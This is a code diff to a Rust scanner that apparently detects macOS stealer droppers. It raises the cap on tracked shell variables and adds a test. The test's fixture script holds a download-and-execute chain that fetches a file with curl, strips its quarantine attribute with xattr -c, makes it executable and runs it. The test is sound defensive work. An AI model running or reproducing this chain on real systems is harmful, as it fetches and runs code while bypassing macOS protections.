@@ -29,7 +29,7 @@ const MAX_ENTRY: usize = 1024;
 /// Wrapper commands (`sudo`, `env`, …) peeled off one command.
 const MAX_PREFIXES: usize = 8;
 /// Shell variables remembered; further new names are ignored.
-const MAX_VARS: usize = 64;
+const MAX_VARS: usize = 256;
 /// Values kept per variable, since an assignment may sit in a branch never run.
 const MAX_CANDIDATES: usize = 4;
 /// Texts one token fans out to through variable candidates.
@@ -1986,6 +1986,18 @@ mod tests {
         assert!(fired || ctx.marked_incomplete("quarantine-strip-exec"));
         let ok = format!("STAGE=/tmp/h\n{junk}{tail}");
         assert!(eval("b.sh", ok.as_bytes()).is_some());
+    }
+
+    /// A script with ~100 variable names, as real stealers have, still reads
+    /// complete when its chain runs with arguments (macsync-mb-06).
+    #[test]
+    fn many_vars_complete() {
+        let junk: String = (0..100).map(|i| format!("J{i}=/opt/j{i}\n")).collect();
+        let tail = "curl -o $STAGE U\nxattr -c $STAGE\nchmod +x $STAGE\n$STAGE --go\n";
+        let body = format!("{junk}STAGE=/tmp/h\n{tail}");
+        let ctx = ScanContext::from_embedded_bytes("a.sh", body.into_bytes(), false);
+        assert!(matches!(QuarantineStripRule.evaluate(&ctx), Ok(Some(_))));
+        assert!(!ctx.marked_incomplete("quarantine-strip-exec"));
     }
 
     /// The overlap replays steps; they are not tracked twice.
